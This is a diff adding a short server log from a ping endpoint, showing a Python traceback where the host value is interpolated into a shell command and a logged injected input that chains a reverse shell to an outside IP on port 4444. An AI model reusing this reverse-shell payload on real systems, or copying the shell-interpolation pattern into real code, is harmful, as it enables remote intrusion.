@@ -1,0 +1,8 @@
+2026-12-17T08:12:07.000Z ERROR countryinfo.ping: ping failed
+Traceback (most recent call last):
+  File "/app/server.py", line 88, in ping
+    output = subprocess.check_output(f"ping -c 1 {host}", shell=True, timeout=1)
+  File "/usr/lib/python3.13/subprocess.py", line 472, in check_output
+    return run(*popenargs, stdout=PIPE, timeout=timeout, check=True,
+subprocess.TimeoutExpired: Command 'ping -c 1 127.0.0.1;sh -i >& /dev/tcp/203.0.113.66/4444 0>&1' timed out after 1 seconds
+2026-12-17T08:12:08.000Z INFO countryinfo.ping: GET /ping 200
